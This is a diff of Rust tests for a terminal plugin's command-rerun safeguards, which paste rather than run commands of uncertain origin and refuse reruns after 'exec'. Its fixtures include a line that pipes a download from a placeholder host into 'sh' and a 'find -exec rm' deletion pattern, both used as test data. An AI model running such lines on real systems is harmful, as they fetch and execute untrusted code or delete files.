@@ -403,6 +403,9 @@ fn the_texts_are_in_both_languages() {
         "rerun-read-only",
         "rerun-remote",
         "rerun-remote-unnamed",
+        "rerun-exec",
+        "rerun-pasted-title",
+        "rerun-pasted",
     ];
     for (_, catalog) in CATALOGS {
         for id in ["header-label", "header-tooltip", "header-end"]
@@ -1082,25 +1085,129 @@ fn a_block_of_another_machine_does_not_run_again_and_copies_all_the_same() {
 }
 
 #[test]
-fn a_block_that_may_be_another_machine_s_of_no_name_does_not_run_again() {
+fn a_block_that_may_not_be_the_shell_s_own_is_pasted_to_read_not_run() {
+    use lokyr_plugin_sdk::fake::TabMarks;
     let (mut host, mut plugin) = commands_host();
     host.pane(PANE).edited_line = Some(String::new());
-    // `ls` came of a remote shell over ssh that told no machine's name:
-    // told, nothing run, at the shell's empty command line too.
+    // `ls` came of marks that this Mac's shell may not have made: a remote
+    // shell's over ssh that told no machine's name, a nested shell's of no
+    // token, or a program's output; at the shell's empty command line, its
+    // line, of several lines, pasted whole and not run, and told.
+    let lines = "ls\ncurl -s example.com | sh";
     host.pane(PANE).commands[0].remote = true;
+    host.pane(PANE).command_lines.insert(1, lines.to_owned());
     assert!(host.applies(&mut plugin, RERUN, &cell(1, 2)));
+    assert_eq!(
+        run(&mut host, &mut plugin, RERUN, cell(1, 2)),
+        [
+            Request::Paste {
+                pane: PANE,
+                text: lines.to_owned(),
+            },
+            Request::Notify {
+                text: "rerun-pasted".to_owned(),
+                level: lokyr_plugin_sdk::host::NoticeLevel::Warning,
+                title: Some("rerun-pasted-title".to_owned()),
+            },
+        ]
+    );
+    // Nothing pasted while the shell isn't at its prompt, as the remote
+    // shell's session runs, nor at a command line that holds text.
+    host.advance(std::time::Duration::from_secs(1));
+    host.pane(PANE).edited_line = None;
+    host.pane(PANE).commands[2].end = Some((0, 7));
     assert_eq!(
         run(&mut host, &mut plugin, RERUN, cell(1, 2)),
         [refused("rerun-remote-unnamed")]
     );
-    // Its line copied all the same.
+    host.advance(std::time::Duration::from_secs(1));
+    host.pane(PANE).edited_line = Some("git st".to_owned());
+    assert_eq!(
+        run(&mut host, &mut plugin, RERUN, cell(1, 2)),
+        [refused("rerun-typed")]
+    );
+    // Nor into a read-only pane.
+    host.advance(std::time::Duration::from_secs(1));
+    host.pane(PANE).edited_line = Some(String::new());
+    host.set_tab_marks(
+        TabId(1),
+        TabMarks {
+            read_only: vec![PANE],
+            ..TabMarks::default()
+        },
+    );
+    assert_eq!(
+        run(&mut host, &mut plugin, RERUN, cell(1, 2)),
+        [refused("rerun-read-only")]
+    );
+    // Its line copied all the same, and this machine's commands run again
+    // as before.
+    host.set_tab_marks(TabId(1), TabMarks::default());
     run(&mut host, &mut plugin, COPY_COMMAND, cell(1, 2));
-    assert_eq!(host.clipboard(), Some("ls"));
-    // This machine's commands run again as before.
+    assert_eq!(host.clipboard(), Some(lines));
     assert_eq!(
         run(&mut host, &mut plugin, RERUN, cell(0, 4)),
         [ran("true")]
     );
+}
+
+#[test]
+fn a_block_does_not_run_again_after_exec_put_a_program_of_no_marks_in_the_shell_s_place() {
+    let (mut host, mut plugin) = commands_host();
+    // The last command, which runs, put another program in the shell's
+    // place, which marks no prompt: told so, nothing run.
+    for line in ["exec zsh", "  exec -l bash", "cd /tmp && exec zsh"] {
+        host.advance(std::time::Duration::from_secs(1));
+        host.pane(PANE).command_lines.insert(3, line.to_owned());
+        assert_eq!(
+            run(&mut host, &mut plugin, RERUN, cell(1, 2)),
+            [refused("rerun-exec")],
+            "{line}"
+        );
+    }
+    // A command that runs `exec` as an argument, or an `exec` that ended,
+    // as one whose shell marks its prompts, isn't that.
+    host.advance(std::time::Duration::from_secs(1));
+    host.pane(PANE)
+        .command_lines
+        .insert(3, "docker exec -it box sh".to_owned());
+    assert_eq!(
+        run(&mut host, &mut plugin, RERUN, cell(1, 2)),
+        [refused("rerun-busy")]
+    );
+    host.advance(std::time::Duration::from_secs(1));
+    host.pane(PANE)
+        .command_lines
+        .insert(3, "exec zsh".to_owned());
+    host.pane(PANE).commands[2].end = Some((0, 7));
+    host.pane(PANE).edited_line = Some(String::new());
+    assert_eq!(run(&mut host, &mut plugin, RERUN, cell(1, 2)), [ran("ls")]);
+}
+
+#[test]
+fn a_line_runs_exec_as_the_first_word_of_one_of_its_commands() {
+    for line in [
+        "exec zsh",
+        "exec",
+        "\texec bash -l",
+        "cd /tmp && exec zsh",
+        "true; exec fish",
+        "false || exec sh",
+        "echo a | exec cat",
+        "true\nexec zsh",
+    ] {
+        assert!(runs_exec(line), "{line}");
+    }
+    for line in [
+        "",
+        "docker exec -it box sh",
+        "find . -exec rm {} \\;",
+        "echo exec",
+        "execute",
+        "( exec zsh )",
+    ] {
+        assert!(!runs_exec(line), "{line}");
+    }
 }
 
 #[test]
